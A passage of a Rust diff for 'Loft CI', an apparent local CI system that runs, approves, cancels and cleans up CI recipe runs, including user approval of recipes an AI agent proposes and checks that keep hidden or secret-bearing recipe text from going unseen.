+        .find_map(|l| l.strip_prefix("ref: refs/heads/")?.split_whitespace().next().map(str::to_string))
+        .ok_or_else(|| Refusal::Failed("Couldn't read the default branch: the repo has none.".into()))
+}
+
+/// [`git`] for a blob, as bytes: no remote needed.
+async fn git_raw(dir: &Path, args: &[&str]) -> Result<Vec<u8>, String> {
+    let out = crate::sys::async_command("git").arg("-C").arg(dir).args(crate::repos::SAFE_GIT).args(args).output().await.map_err(|e| e.to_string())?;
+    if !out.status.success() {
+        return Err(String::from_utf8_lossy(&out.stderr).trim().to_string());
+    }
+    Ok(out.stdout)
+}
+
+/// What a CI run is recorded for: the commit's tree and the recipe's text.
+fn content_key(tree: &str, recipe: &str) -> String {
+    use sha2::{Digest, Sha256};
+    Sha256::digest(format!("{tree}\n{recipe}")).iter().map(|b| format!("{b:02x}")).collect()
+}
+
+/// A CI run for commit `sha` of `project`: a green one already recorded for the same content (`reused`), one of it
+/// that is queued or running, or a new one, queued to run in its turn. The commit shows it on GitHub as the "Loft CI"
+/// status, on the repo `on_github` (a Delivery's), else on the project's `origin` when that is on GitHub.
+pub async fn request(state: &AppState, project: &str, sha: &str, on_github: Option<&str>) -> Result<(CiRun, bool), Refusal> {
+    request_in(state, project, sha, on_github, &[], None).await.map(|(run, reused, _)| (run, reused))
+}
+
+/// The CI recipe a commit has when it differs from its base branch's: a change a branch made, which counts only once
+/// the user approves it for the branch's Delivery (spec #703).
+#[derive(Debug, Clone, PartialEq)]
+pub struct Changed {
+    /// The commit's recipe, empty when it removed the file.
+    pub text: String,
+    /// The base branch's, and the base branch.
+    pub base: String,
+    pub branch: String,
+    /// Why the user can't be asked to approve it, so Loft refuses it itself: the commit removed the recipe, or it isn't
+    /// a valid one, or the card couldn't show all of it.
+    pub problem: Option<String>,
+}
+
+impl Changed {
+    pub fn version(&self) -> String {
+        recipe_version(&self.text)
+    }
+}
+
+/// What tells one version of a recipe from another.
+pub fn recipe_version(text: &str) -> String {
+    use sha2::{Digest, Sha256};
+    Sha256::digest(text.as_bytes()).iter().map(|b| format!("{b:02x}")).collect()
+}
+
+/// [`request`] for a commit of a Delivery's branch: its CI run uses the base branch's recipe, unless the commit's own
+/// differs from it and its version is one of `approved` (the changes the user approved for that Delivery). A commit whose
+/// recipe differs from the base branch's comes back with the change, approved or not. `first`, the first recipe the
+/// user approved for that Delivery (#783), stands in for the base branch's when it has none.
+pub async fn request_in(state: &AppState, project: &str, sha: &str, on_github: Option<&str>, approved: &[String], first: Option<&str>) -> Result<(CiRun, bool, Option<Changed>), Refusal> {
+    let sha = sha.trim();
+    if sha.len() < 7 || sha.len() > 64 || !sha.chars().all(|c| c.is_ascii_hexdigit()) {
+        return Err(Refusal::Bad(format!("`{sha}` isn't a commit SHA.")));
+    }
+    let mut read = read_base(state, project, None, first.filter(|t| !t.is_empty())).await?;
+    let project = crate::repos::project_name(project).map_err(Refusal::Bad)?;
+    let (commit, tree, own) = commit_of(state, &read, sha).await?;
+    let changed = commit_recipe(&read, own);
+    if let Some(c) = changed.as_ref().filter(|c| c.problem.is_none() && approved.contains(&c.version())) {
+        // Checked when it was seen: a valid recipe.
+        read.recipe = parse(&c.text).map_err(|e| Refusal::Invalid(format!("{RECIPE_FILE} on `{}` isn't a valid CI recipe: {e}", short(&commit))))?;
+        (read.text, read.approved) = (c.text.clone(), true);
+    }
+    let repo = on_github.map(str::to_string).or_else(|| read.remote.slug.clone());
+    let (run, reused) = start(state, read, project, commit.clone(), tree).await?;
+    if let Some(repo) = repo {
+        show(state, &repo, &commit, &run);
+    }
+    Ok((run, reused, changed))
+}
+
+/// Commit `sha` fetched into `read`'s checkout: its full SHA, its tree and its own recipe's bytes (None without one).
+async fn commit_of(state: &AppState, read: &Read, sha: &str) -> Result<(String, String, Option<Vec<u8>>), Refusal> {
+    let lock = state.ci.checkout_lock(&read.dir);
+    let _git = lock.lock().await;
+    let (commit, tree) = fetch_commit(&read.dir, &read.remote, sha).await?;
+    let own = git_raw(&read.dir, &["cat-file", "blob", &format!("{commit}:{RECIPE_FILE}")]).await.ok();
+    Ok((commit, tree, own))
+}
+
+/// The change commit `sha` of `project` makes to the CI recipe of its base branch, as [`request_in`] reads it but
+/// with no CI run: None when the commit has the same recipe. When the base branch has none, the change is to `first`,
+/// the first recipe the user approved for the commit's Delivery, or, empty, the recipe the commit adds (#783): None
+/// when it adds none.
+pub async fn recipe_change(state: &AppState, project: &str, sha: &str, first: &str) -> Result<Option<Changed>, Refusal> {
+    let read = read_base(state, project, None, Some(first)).await?;
+    let (_, _, own) = commit_of(state, &read, sha.trim()).await?;
+    Ok(commit_recipe(&read, own))
+}
+
+/// Whether commit `newer` of `project` has commit `older` in its history (or is it), as Loft's checkout knows them: a
+/// CI run of `newer` runs `older`'s changes too. No when Loft can't tell.
+pub async fn contains(state: &AppState, project: &str, newer: &str, older: &str) -> bool {
+    if newer.starts_with(older) || older.starts_with(newer) {
+        return true;
+    }
+    let Ok((_, remote, dir)) = checkout_of(state, project).await else { return false };
+    if !dir.join(".git").is_dir() {
+        return false;
+    }
+    let lock = state.ci.checkout_lock(&dir);
+    let _git = lock.lock().await;
+    git(&dir, &remote, &["merge-base", "--is-ancestor", older, newer]).await.is_ok()
+}
+
+/// The change a commit's recipe (`own`, its bytes; None without one) makes to `read`'s, the base branch's: None when
+/// they are the same.
+fn commit_recipe(read: &Read, own: Option<Vec<u8>>) -> Option<Changed> {
+    let (text, problem) = match own {
+        None if read.text.is_empty() => return None,
+        None => (String::new(), Some(format!("the branch removes {RECIPE_FILE}, and a Delivery's branch can't turn Loft CI off"))),
+        Some(b) if b.len() > MAX_RECIPE => (String::from_utf8_lossy(&b[..MAX_RECIPE]).into_owned(), Some(format!("it is over {} KB", MAX_RECIPE / 1024))),
+        Some(b) => match String::from_utf8(b) {
+            Err(e) => (String::from_utf8_lossy(e.as_bytes()).into_owned(), Some("it isn't UTF-8 text".into())),
+            Ok(t) if t == read.text => return None,
+            Ok(t) => {
+                let problem = match parse(&t) {
+                    Err(e) => Some(format!("it isn't a valid CI recipe: {e}")),
+                    // The user approves what their card shows: all of it, exactly.
+                    Ok(_) if crate::heartbeat::hides_text(&t) => Some("it has invisible or blank-drawing characters, so the user wouldn't see all of it".into()),
+                    Ok(_) if crate::needs_you::redact(&t) != t => Some("it has something that looks like a secret or a token, which the user's card would hide".into()),
+                    Ok(_) if spaced_out(&read.text, &t) => Some(format!("a line the branch adds has a run of {SPACED_OUT} or more spaces or tabs after its start, which could push the rest of it out of the user's sight")),
+                    Ok(_) => None,
+                };
+                (t, problem)
+            }
+        },
+    };
+    Some(Changed { text, base: read.text.clone(), branch: read.branch.clone(), problem })
+}
+
+fn short(sha: &str) -> &str {
+    &sha[..sha.len().min(7)]
+}
+
+/// How many spaces or tabs in a row, inside a line, [`spaced_out`] refuses.
+const SPACED_OUT: usize = 4;
+
+/// Whether a line `text` adds to recipe `base` (a `+` line of their [`diff`]) has a run of [`SPACED_OUT`] or more spaces
+/// or tabs after its first other character: what could push the end of a line (a `|| true`) far out of the user's sight
+/// on their card. A line's indentation is fine, and so are the base branch's own lines, aligned columns and all: the
+/// user wrote those.
+fn spaced_out(base: &str, text: &str) -> bool {
+    diff(base, text).lines().filter_map(|l| l.strip_prefix('+')).any(|l| {
+        let mut run = 0;
+        l.trim_start_matches([' ', '\t']).chars().any(|c| {
+            run = if c == ' ' || c == '\t' { run + 1 } else { 0 };
+            run >= SPACED_OUT
+        })
+    })
+}
+
+/// The most lines of a recipe change [`diff`] matches up one by one; past it the changed middle shows as removed, then
+/// added.
+const DIFF_CELLS: usize = 4_000_000;
+
+/// A change from recipe `old` to `new`, every line of both: ` ` for a line both have, `-` for one only `old` has and `+`
+/// for one only `new` has, matched on their longest common run of lines, so each changed line shows beside the ones
+/// around it. No header: Needs you names the file.
+pub fn diff(old: &str, new: &str) -> String {
+    let (a, b): (Vec<&str>, Vec<&str>) = (old.lines().collect(), new.lines().collect());
+    let head = a.iter().zip(&b).take_while(|(x, y)| x == y).count();
+    let tail = a[head..].iter().rev().zip(b[head..].iter().rev()).take_while(|(x, y)| x == y).count();
+    let (x, y) = (&a[head..a.len() - tail], &b[head..b.len() - tail]);
+    let (n, m) = (x.len(), y.len());
+    let mut out: Vec<String> = a[..head].iter().map(|l| format!(" {l}")).collect();
+    if (n + 1) * (m + 1) > DIFF_CELLS {
+        out.extend(x.iter().map(|l| format!("-{l}")).chain(y.iter().map(|l| format!("+{l}"))));
+    } else {
+        // lcs[i][j]: the longest common run of x[i..] and y[j..].
+        let mut lcs = vec![vec![0u32; m + 1]; n + 1];
+        for i in (0..n).rev() {
+            for j in (0..m).rev() {
+                lcs[i][j] = if x[i] == y[j] { lcs[i + 1][j + 1] + 1 } else { lcs[i + 1][j].max(lcs[i][j + 1]) };
+            }
+        }
+        let (mut i, mut j) = (0, 0);
+        while i < n || j < m {
+            if i < n && j < m && x[i] == y[j] {
+                out.push(format!(" {}", x[i]));
+                (i, j) = (i + 1, j + 1);
+            } else if j == m || (i < n && lcs[i + 1][j] >= lcs[i][j + 1]) {
+                out.push(format!("-{}", x[i]));
+                i += 1;
+            } else {
+                out.push(format!("+{}", y[j]));
+                j += 1;
+            }
+        }
+    }
+    out.extend(a[a.len() - tail..].iter().map(|l| format!(" {l}")));
+    out.join("\n")
+}
+
+/// The CI run of `commit` (its tree `tree`) with `read`'s recipe: the green one its content has (`reused`), the one
+/// queued or running, or a new one, queued to run in its turn. A run of a recipe the base branch doesn't have (the
+/// Lead's try) leaves no checkout behind once it ends, unless another run needs it.
+async fn start(state: &AppState, read: Read, project: String, commit: String, tree: String) -> Result<(CiRun, bool), Refusal> {
+    let content = content_key(&tree, &read.text);
+    let _record = state.ci.record.lock().await;
+    if let Some(found) = recorded(state, &project, &content)? {
+        return Ok(found);
+    }
+    // A tried recipe nobody reviewed yet holds the one CI turn no longer than TRY_COMMAND_MAX a command.
+    let cap = |s: &Step| match read.proposed && s.timeout_secs > TRY_COMMAND_MAX {
+        true => (format!("{}m", TRY_COMMAND_MAX / 60), TRY_COMMAND_MAX),
+        false => (s.timeout.clone(), s.timeout_secs),
+    };
+    let commands = [("prepare", &read.recipe.prepare), ("check", &read.recipe.check)]
+        .into_iter()
+        .flat_map(|(phase, steps)| steps.iter().map(move |s| (phase, s)))
+        .map(|(phase, s)| CommandRun {
+            phase: phase.into(),
+            name: s.name.clone(),
+            run: s.run.clone(),
+            timeout: cap(s).0,
+            timeout_secs: cap(s).1,
+            state: "waiting".into(),
+            exit_code: None,
+            duration_ms: None,
+            group: None,
+        })
+        .collect();
+    let run = CiRun {
+        id: uuid::Uuid::new_v4().to_string(),
+        project,
+        sha: commit,
+        tree,
+        content,
+        branch: read.branch,
+        tried: read.proposed,
+        approved: read.approved,
+        state: "queued".into(),
+        error: None,
+        created_at: crate::db::now(),
+        started_at: None,
+        ended_at: None,
+        duration_ms: None,
+        commands,
+        first: None,
+    };
+    save(state, &run).map_err(|e| Refusal::Failed(e.to_string()))?;
+    let (st, queued) = (state.clone(), run.clone());
+    // A Delivery's first recipe keeps the checkout for its next CI runs, like a recipe on the base branch.
+    let (dir, remote, on_base) = (read.dir, read.remote, read.on_base || read.approved);
+    let (tx, mut cancel) = tokio::sync::watch::channel(None);
+    state.ci.cancels.lock().unwrap_or_else(|e| e.into_inner()).insert(run.id.clone(), tx);
+    tokio::spawn(async move {
+        let project = queued.project.clone();
+        {
+            // Its turn, unless it is cancelled while it waits: then it never runs.
+            let turn = tokio::select! {
+                biased;
+                why = cancelled(&mut cancel) => {
+                    end_cancelled(&st, queued.clone(), &why);
+                    None
+                }
+                turn = st.ci.turn.lock() => Some(turn),
+            };
+            if let Some(_turn) = turn {
+                execute(&st, queued.clone(), dir.clone(), remote, &mut cancel).await;
+            }
+        }
+        st.ci.cancels.lock().unwrap_or_else(|e| e.into_inner()).remove(&queued.id);
+        if !on_base {
+            leave(&st, &dir, &project).await;
+        }
+        settle_checkout(&st, &project).await;
+    });
+    Ok((run, false))
+}
+
+/// Why the CI run whose cancel `rx` is was cancelled, once it is; never when it can't be any more.
+async fn cancelled(rx: &mut tokio::sync::watch::Receiver<Option<String>>) -> String {
+    let why = rx.wait_for(Option::is_some).await.map(|why| why.clone().unwrap_or_default());
+    match why {
+        Ok(why) => why,
+        Err(_) => std::future::pending().await,
+    }
+}
+
+/// Cancels CI run `id` (`why`, like "a newer submit of #41 replaced it"), when it is queued or running in this Loft:
+/// queued, it never runs; running, every process it started is ended. Whether there was one to cancel.
+pub fn cancel(state: &AppState, id: &str, why: &str) -> bool {
+    let cancels = state.ci.cancels.lock().unwrap_or_else(|e| e.into_inner());
+    let Some(tx) = cancels.get(id) else { return false };
+    tx.send_if_modified(|w| {
+        let first = w.is_none();
+        if first {
+            *w = Some(why.to_string());
+        }
+        first
+    })
+}
+
+/// Records `run`, cancelled before its turn (`why`).
+fn end_cancelled(state: &AppState, mut run: CiRun, why: &str) {
+    run.state = "cancelled".into();
+    run.error = Some(why.to_string());
+    for c in &mut run.commands {
+        c.state = "skipped".into();
+    }
+    run.ended_at = Some(crate::db::now());
+    let _ = save(state, &run);
+    post_later(state, &run.id);
+}
+
+/// The CI run `content` of `project` already has: a green one (`reused`), or one queued or running.
+fn recorded(state: &AppState, project: &str, content: &str) -> Result<Option<(CiRun, bool)>, Refusal> {
+    if let Some(run) = load(state.db.ci_run_for(project, content, &["passed"]))? {
+        return Ok(Some((run, true)));
+    }
+    Ok(load(state.db.ci_run_for(project, content, &["queued", "running"]))?.map(|run| (run, false)))
+}
+
+/// Removes Loft's checkout `dir` of `project`, which has no recipe on its base branch, unless a CI run needs it.
+async fn leave(state: &AppState, dir: &Path, project: &str) {
+    let lock = state.ci.checkout_lock(dir);
+    let _git = lock.lock().await;
+    if !in_use(state, project) {
+        remove_checkout(dir);
+    }
+}
+
+// ---- On disk: the checkout while a Delivery is under way, logs for 7 days ------------
+
+/// How long a CI run's logs stay after it ended. Its record stays.
+pub const LOGS_KEPT: Duration = Duration::from_secs(7 * 24 * 60 * 60);
+
+/// Whether a Delivery of `project` is under way (started and not ended), so its Loft CI checkout stays.
+fn delivery_under_way(state: &AppState, project: &str) -> bool {
+    state.db.all_deliveries().map_or(true, |all| all.iter().any(|d| crate::delivery::under_way(d) && crate::repos::project_name(&d.project).is_ok_and(|p| p == project)))
+}
+
+/// The last Delivery under way of `project` may have ended: its Loft CI checkout goes now, or once the CI runs that
+/// use it end.
+pub fn delivery_ended(state: &AppState, project: &str) {
+    let Ok(project) = crate::repos::project_name(project) else { return };
+    if project.is_empty() || !checkout_dir(state, &project).exists() {
+        return;
+    }
+    state.ci.ending.lock().unwrap_or_else(|e| e.into_inner()).insert(project.clone());
+    if let Ok(rt) = tokio::runtime::Handle::try_current() {
+        let st = state.clone();
+        rt.spawn(async move { settle_checkout(&st, &project).await });
+    }
+}
+
+/// Removes the Loft CI checkout of `project` whose last Delivery ended ([`delivery_ended`]), unless a Delivery of it is
+/// under way again, or a CI run still uses it (its end calls this again).
+async fn settle_checkout(state: &AppState, project: &str) {
+    let ending = |st: &AppState| st.ci.ending.lock().unwrap_or_else(|e| e.into_inner()).contains(project);
+    if !ending(state) {
+        return;
+    }
+    let dir = checkout_dir(state, project);
+    let lock = state.ci.checkout_lock(&dir);
+    let _git = lock.lock().await;
+    if in_use(state, project) {
+        return;
+    }
+    if !delivery_under_way(state, project) {
+        remove_checkout(&dir);
+    }
+    state.ci.ending.lock().unwrap_or_else(|e| e.into_inner()).remove(project);
+}
+
+/// Each Loft CI checkout on disk, and its project when Loft can tell (a project with a Delivery, a CI run or a folder in
+/// the projects folder): None for one no project of this Loft makes.
+pub fn checkouts(state: &AppState) -> Vec<(PathBuf, Option<String>)> {
+    let dir = root(state).join("checkouts");
+    let Ok(entries) = std::fs::read_dir(&dir) else { return vec![] };
+    let mut projects: Vec<String> = state.db.all_deliveries().unwrap_or_default().into_iter().filter_map(|d| crate::repos::project_name(&d.project).ok()).collect();
+    let runs = state.db.ci_runs_in(&["queued", "running", "passed", "failed", "error", "cancelled"]).unwrap_or_default();
+    projects.extend(runs.iter().filter_map(|r| serde_json::from_str::<CiRun>(r).ok()).map(|r| r.project));
+    let folder = state.settings.boot().projects_dir.clone();
+    projects.extend(std::fs::read_dir(folder).into_iter().flatten().flatten().filter_map(|e| e.file_name().to_str().map(str::to_string)));
+    projects.sort();
+    projects.dedup();
+    let by_dir: HashMap<PathBuf, String> = projects.into_iter().filter(|p| !p.is_empty()).map(|p| (checkout_dir(state, &p), p)).collect();
+    let mut found: Vec<(PathBuf, Option<String>)> = entries.flatten().map(|e| e.path()).filter(|p| p.symlink_metadata().is_ok_and(|m| m.is_dir())).map(|p| {
+        let project = by_dir.get(&p).cloned();
+        (p, project)
+    }).collect();
+    found.sort();
+    found
+}
+
+/// Whether `path` is a Loft CI checkout, as [`checkouts`] lists them.
+pub fn is_checkout(state: &AppState, path: &Path) -> bool {
+    path.parent() == Some(root(state).join("checkouts").as_path())
+}
+
+/// One Loft CI checkout as Clean all lists it: its project, why Clean won't delete it now (a CI run uses it) and
+/// whether a Delivery of its project is under way (the Sweep leaves it then).
+pub struct Listed {
+    pub path: PathBuf,
+    pub project: Option<String>,
+    pub blocked: Option<String>,
+    pub under_way: bool,
+}
+
+/// Each Loft CI checkout on disk, as Clean all lists it.
+pub fn clean_items(state: &AppState) -> Vec<Listed> {
+    checkouts(state)
+        .into_iter()
+        .map(|(path, project)| {
+            let used = project.as_deref().is_some_and(|p| in_use(state, p));
+            let under_way = project.as_deref().is_some_and(|p| delivery_under_way(state, p));
+            Listed { path, project, blocked: used.then(|| "a CI run is using it".to_string()), under_way }
+        })
+        .collect()
+}
+
+/// Removes the Loft CI checkout `path` (Clean, or the Sweep with `sweeping`): Err says why it stays (a CI run uses it;
+/// for the Sweep, a Delivery of its project is under way too). The next CI run of its project makes it again.
+pub async fn remove_listed(state: &AppState, path: &Path, sweeping: bool) -> Result<(), String> {
+    let Some((dir, project)) = checkouts(state).into_iter().find(|(p, _)| p == path) else { return Err("gone".into()) };
+    let lock = state.ci.checkout_lock(&dir);
+    let _git = lock.lock().await;
+    if let Some(p) = &project {
+        if in_use(state, p) {
+            return Err("a CI run is using it".into());
+        }
+        if sweeping && delivery_under_way(state, p) {
+            return Err(format!("a Delivery of {p} is under way"));
+        }
+    }
+    remove_checkout(&dir);
+    if dir.exists() { Err("couldn't remove all of it".into()) } else { Ok(()) }
+}
+
+/// The daily Sweep's part for Loft CI: each checkout left with no Delivery of its project under way and no CI run using
+/// it, and the logs of the CI runs that ended over [`LOGS_KEPT`] ago (their records stay). What it removed, and what it
+/// left with why.
+pub async fn sweep(state: &AppState, now: chrono::DateTime<chrono::Utc>) -> (Vec<crate::sweep::Line>, Vec<crate::sweep::Skip>) {
+    let (mut lines, mut skipped) = (vec![], vec![]);
+    let rel = |p: &Path| format!("{FOLDER}/checkouts/{}", p.file_name().unwrap_or_default().to_string_lossy());
+    for (dir, _) in checkouts(state) {
+        let bytes = crate::sweep::size(&dir);
+        let command = crate::sweep::rm_command(&dir);
+        match remove_listed(state, &dir, true).await {
+            Ok(()) => lines.push(crate::sweep::Line { agent: String::new(), rel: rel(&dir), path: dir, bytes, error: None, command, done: String::new(), anyway: None }),
+            Err(why) => skipped.push(crate::sweep::Skip { agent: String::new(), rel: rel(&dir), reason: why }),
+        }
+    }
+    let logs = root(state).join("logs");
+    let since = now - chrono::Duration::from_std(LOGS_KEPT).unwrap_or_default();
+    let (mut gone, mut bytes, mut error) = (0, 0, None);
+    for e in std::fs::read_dir(&logs).into_iter().flatten().flatten() {
+        let (path, id) = (e.path(), e.file_name().to_string_lossy().into_owned());
+        if !e.file_type().is_ok_and(|t| t.is_dir()) {
+            continue;
+        }
+        // Ended over a week ago, by its record; a log with no record goes by its last change.
+        let ended = match get(state, &id) {
+            Some(r) if matches!(r.state.as_str(), "queued" | "running") => continue,
+            Some(r) => r.ended_at.or(Some(r.created_at)).and_then(|t| chrono::DateTime::parse_from_rfc3339(&t).ok()).map(|t| t.with_timezone(&chrono::Utc)),
+            None => e.metadata().and_then(|m| m.modified()).ok().map(chrono::DateTime::<chrono::Utc>::from),
+        };
+        if ended.is_none_or(|t| t > since) {
+            continue;
+        }
+        let size = crate::sweep::size(&path);
+        match std::fs::remove_dir_all(&path) {
+            Ok(()) => (gone, bytes) = (gone + 1, bytes + size),
+            Err(err) => error = Some(format!("{id}: {err}")),
+        }
+    }
+    if gone > 0 || error.is_some() {
+        let done = format!("Deleted the logs of {gone} CI run{} that ended over 7 days ago from", if gone == 1 { "" } else { "s" });
+        lines.push(crate::sweep::Line { agent: String::new(), rel: format!("{FOLDER}/logs"), path: logs, bytes, error, command: String::new(), done, anyway: None });
+    }
+    (lines, skipped)
+}
+
+/// A CI run of `text`, a CI recipe `lead` proposes for `project`, on the head of its base branch, before it opens the
+/// PR that adds it: the green one this content already has (`reused`), the one of it queued or running, or, once the
+/// user allowed this exact recipe ([`approve_try`]), a new one queued to run in its turn. It changes nothing in the
+/// repo: the project's Loft CI stays as its base branch's recipe says (off without one) until the user merges the PR.
+pub async fn try_recipe(state: &AppState, lead: &crate::db::Agent, project: &str, text: &str) -> Result<(CiRun, bool), Refusal> {
+    if text.trim().is_empty() {
+        return Err(Refusal::Bad("recipe is required: the text of the loft-ci.toml you propose.".into()));
+    }
+    if text.len() > MAX_RECIPE {
+        return Err(Refusal::Invalid(format!("The proposed CI recipe isn't valid: it is over {} KB.", MAX_RECIPE / 1024)));
+    }
+    // A recipe that isn't one, or that the user couldn't read whole on their card, is refused before Loft makes a
+    // checkout for it.
+    parse(text).map_err(|e| Refusal::Invalid(format!("The proposed CI recipe isn't valid: {e}")))?;
+    if crate::heartbeat::hides_text(text) {
+        return Err(Refusal::Bad("Nothing ran: the recipe has invisible or blank-drawing characters (zero-width, bidi, braille blank, Hangul filler, runs of no-break spaces), so the user wouldn't see all of it before allowing it. Use plain text.".into()));
+    }
+    // The card shows the recipe redacted, so a part it hides would run unseen.
+    if crate::needs_you::redact(text) != text {
+        return Err(Refusal::Bad("Nothing ran: a recipe you try can't contain secrets or token-like strings, since the user's card would hide them. Read them from the machine's environment or files instead.".into()));
+    }
+    let (project, remote, dir) = checkout_of(state, project).await?;
+    // The checkout's lock is held until the run is recorded: a tried run that ends meanwhile removes the checkout
+    // only when no run is queued. Not while the user is asked: the project's own CI runs use the checkout.
+    let lock = state.ci.checkout_lock(&dir);
+    let mut allowed = false;
+    loop {
+        let git = lock.lock().await;
+        let mut kept = true;
+        // What this recipe on the base branch's head already has, or the branch to ask about, or, once allowed, a run.
+        let out = async {
+            let read = read_held(state, &project, remote.clone(), dir.clone(), Some(text), None).await?;
+            kept = read.on_base;
+            let (commit, tree) = fetch_commit(&read.dir, &read.remote, &read.base.clone()).await?;
+            if !allowed {
+                return Ok(recorded(state, &project, &content_key(&tree, text))?.ok_or(read.branch));
+            }
+            // The Lead's earlier try is moot now: it stops, rather than hold the CI turn this one waits for.
+            cancel_tried(state, &project, &content_key(&tree, text));
+            start(state, read, project.clone(), commit, tree).await.map(Ok)
+        }
+        .await;
+        drop(git);
+        // Without a recipe on the base branch, the checkout goes unless a run of it waits its turn, or the user is
+        // asked about one.
+        if !kept && !matches!(out, Ok(Ok((_, false)) | Err(_))) {
+            leave(state, &dir, &project).await;
+        }
+        match out? {
+            Ok(found) => return Ok(found),
+            Err(branch) => {
+                if let Err(e) = approve_try(state, lead, &project, &branch, text).await {
+                    if !kept {
+                        leave(state, &dir, &project).await;
+                    }
+                    return Err(e);
+                }
+                allowed = true;
+            }
+        }
+    }
+}
+
+/// The longest a command of a tried recipe runs, whatever its timeout: it holds the one CI turn of this Loft.
+const TRY_COMMAND_MAX: u64 = 30 * 60;
+
+/// Cancels `project`'s tried CI runs that are queued or running, but one of `content`.
+fn cancel_tried(state: &AppState, project: &str, content: &str) {
+    let rows = state.db.ci_runs_in(&["queued", "running"]).unwrap_or_default();
+    for run in rows.iter().filter_map(|r| serde_json::from_str::<CiRun>(r).ok()).filter(|r| r.tried && r.project == project && r.content != content) {
+        cancel(state, &run.id, "the Lead tried another recipe");
+    }
+}
+
+/// How long a tried recipe waits for the user to allow it.
+#[cfg(not(test))]
+const TRY_ASK: Duration = crate::agents::PERMISSION_TIMEOUT;
+#[cfg(test)]
+const TRY_ASK: Duration = Duration::from_secs(3);
+
+/// The name of Loft's own ask before a tried recipe runs: no agent can send or request it, and it's only ever allowed
+/// once.
+pub const TRY_TOOL: &str = "LoftCiTry";
+
+/// Asks the user to allow the CI recipe `text` that `lead` tries for `project` on `branch`, shown whole: every `run` in
+/// it runs as the user, so each new recipe is asked about, whatever the Lead's permission mode or rules.
+async fn approve_try(state: &AppState, lead: &crate::db::Agent, project: &str, branch: &str, text: &str) -> Result<(), Refusal> {
+    let input = json!({ "command": text, "project": project, "branch": branch });
+    // What Allow does goes first: the start of a long reason is what shows.
+    let reason = format!(
+        "Allow runs every `run` of this CI recipe once, now, as you, in a checkout of {project} of its own at the head of `{branch}`. {} wants to try it before proposing it in a PR; it changes nothing in the repo.",
+        lead.name
+    );
+    let d = crate::agents::ask_permission_for(state, &lead.id, "prompt", TRY_TOOL, input, &reason, "", String::new(), TRY_ASK).await;
+    if d.allow {
+        return Ok(());
+    }
+    let why = d.message.unwrap_or_else(|| "the user denied it.".into());
+    Err(Refusal::Bad(format!("Nothing ran: {why} Ask the user what they'd change before you try a recipe again.")))
+}
+
+/// The full SHA of commit `sha` and its tree, fetched into the checkout when it isn't there yet.
+async fn fetch_commit(dir: &Path, remote: &Remote, sha: &str) -> Result<(String, String), Refusal> {
+    let commit = format!("{sha}^{{commit}}");
+    let mut fetched = Ok(String::new());
+    if git(dir, remote, &["rev-parse", "--verify", "--quiet", &commit]).await.is_err() {
+        // Every branch first: a server may refuse a commit asked for by its SHA. Then the SHA itself (GitHub serves
+        // any commit of the repo), when it is a full one: refused, the commit isn't there.
+        fetched = git(dir, remote, &["fetch", "-q", "--no-tags", "origin", "+refs/heads/*:refs/remotes/origin/*"]).await;
+        if fetched.is_ok() && git(dir, remote, &["rev-parse", "--verify", "--quiet", &commit]).await.is_err() && sha.len() == 40 {
+            let _ = git(dir, remote, &["fetch", "-q", "--no-tags", "origin", sha]).await;
+        }
+    }
+    // A fetch that failed (the network, the token) isn't a missing commit.
+    let full = git(dir, remote, &["rev-parse", "--verify", "--quiet", &commit]).await.map_err(|_| match &fetched {
+        Err(e) => Refusal::Failed(format!("Couldn't fetch commit {sha} from the project's repo: {e}")),
+        Ok(_) => Refusal::Bad(format!("There's no commit {sha} in the project's repo.")),
+    })?;
+    let tree = git(dir, remote, &["rev-parse", "--verify", "--quiet", &format!("{full}^{{tree}}")]).await.map_err(Refusal::Failed)?;
+    Ok((full, tree))
+}
+
+fn load(row: anyhow::Result<Option<String>>) -> Result<Option<CiRun>, Refusal> {
+    let row = row.map_err(|e| Refusal::Failed(e.to_string()))?;
+    Ok(row.and_then(|data| serde_json::from_str(&data).ok()))
+}
+
+fn save(state: &AppState, run: &CiRun) -> anyhow::Result<()> {
+    state.db.save_ci_run(&run.id, &run.project, &run.content, &run.state, &run.created_at, &serde_json::to_string(run)?)?;
+    crate::delivery::ci_run_moved(state, &run.id);
+    Ok(())
+}
+
+/// The recorded CI run `id`.
+pub fn get(state: &AppState, id: &str) -> Option<CiRun> {
+    load(state.db.ci_run(id)).ok().flatten()
+}
+
+/// Runs `run` in Loft's checkout `dir`, saving it as each command starts and ends. A tried recipe runs in a clone of
+/// `dir` of its own instead, removed once the run ends. Cancelled (`cancel`), the command running is stopped with
+/// every process it started, and the rest are skipped. A check that failed for the code is run again once from
+/// scratch ([`retries`]): the run's result is then the second one's.
+async fn execute(state: &AppState, mut run: CiRun, dir: PathBuf, remote: Remote, cancel: &mut tokio::sync::watch::Receiver<Option<String>>) {
+    let started = Instant::now();
+    run.state = "running".into();
+    run.started_at = Some(crate::db::now());
+    let _ = save(state, &run);
+    post_later(state, &run.id);
+    let logs = logs_dir(state, &run.id);
+    let work = if run.tried { try_dir(state, &run.id) } else { dir.clone() };
+    let ready = async {
+        let lock = state.ci.checkout_lock(&dir);
+        let _git = lock.lock().await;
+        if let Some(p) = place_problem(state, &dir) {
+            return Err(format!("Loft CI won't run there: {p}."));
+        }
+        // The checkout may have gone since the run was asked for (its last Delivery ended, or Clean): made again.
+        prepare_checkout(state, &dir, &remote).await.map_err(Refusal::message)?;
+        fetch_commit(&dir, &remote, &run.sha).await.map_err(Refusal::message)?;
+        if run.tried {
+            clone_for_try(state, &dir, &work, &remote).await?;
+        }
+        // The exact commit, with nothing left of another one: no file it doesn't have. Ignored build output stays.
+        git(&work, &remote, &["checkout", "-q", "--force", "--detach", &run.sha]).await?;
+        git(&work, &remote, &["clean", "-q", "-ffd"]).await?;
+        crate::owner_only::create_dir(&logs, true).map_err(|e| format!("Couldn't make {}: {e}", logs.display()))
+    }
+    ;
+    // A cancel stops the setup's git too (it ends with the future), with no command run.
+    match unless_cancelled(cancel, ready).await {
+        Err(why) => stop_unrun(&mut run, why),
+        Ok(Err(e)) => {
+            run.state = "error".into();
+            run.error = Some(e);
+        }
+        Ok(Ok(())) => {
+            attempt(state, &mut run, &work, &logs, cancel).await;
+            if retries(state, &run) {
+                let again = unless_cancelled(cancel, from_scratch(state, &mut run, &dir, &work, &remote, &logs)).await;
+                match again {
+                    Ok(Ok(())) => attempt(state, &mut run, &work, &logs, cancel).await,
+                    Ok(Err(e)) => tracing::warn!("CI run {}: couldn't run it again from scratch, so its failure stands: {e}", run.id),
+                    Err(why) => stop_unrun(&mut run, why),
+                }
+            }
+        }
+    }
+    if run.tried {
+        remove_checkout(&work);
